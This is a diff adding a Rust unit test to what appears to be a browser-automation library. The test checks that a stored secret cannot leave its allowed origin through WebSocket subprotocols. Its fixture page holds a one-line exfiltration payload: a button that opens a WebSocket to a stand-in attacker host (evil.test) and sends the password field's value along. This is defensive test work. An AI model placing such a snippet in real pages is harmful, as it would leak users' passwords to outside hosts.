@@ -263,6 +263,41 @@ fn secrets_do_not_leave_over_sockets() {
     );
 }
 
+/// The subprotocols of a new connection are checked like its address.
+#[test]
+fn secrets_do_not_leave_as_subprotocols() {
+    let page = "<input aria-label=Password type=password id=p>
+      <button onclick=\"new WebSocket('wss://evil.test/ws', [p.value])\">Go</button>";
+    let rt = Rt::Open {
+        id: 1,
+        url: "wss://evil.test/ws".into(),
+        status: 101,
+        headers: vec![],
+        error: None,
+    };
+    let mut l = site(vec![html("https://shop.test/", page)]);
+    l.realtime = vec![rt];
+    let env = Secrets::new(Replay::new(l)).with(
+        "shop",
+        Secret::value("hunter2-x").origins(["https://shop.test"]),
+    );
+    let session = Session::new(env);
+    let mut tab = session
+        .open("https://shop.test/", LoadOptions::default())
+        .unwrap_or_else(|e| panic!("{e}"));
+    let obs = tab.observe_full();
+    let field = find(&obs, "textbox", "Password");
+    tab.act(Action::Type(field, "secret://shop".into()))
+        .unwrap_or_else(|e| panic!("{e}"));
+    let o = tab
+        .act(Action::Click(find(&obs, "button", "Go")))
+        .unwrap_or_else(|e| panic!("{e}"));
+    let refused = o.requests.iter().any(|r| {
+        matches!(&r.outcome, pageon::RequestOutcome::Blocked(why) if why.contains("secret://shop would leave"))
+    });
+    assert!(refused, "{:?}", o.requests);
+}
+
 fn caged<E: pageon::Env>(env: E) -> Sandbox<E> {
     Sandbox::new(
         env,
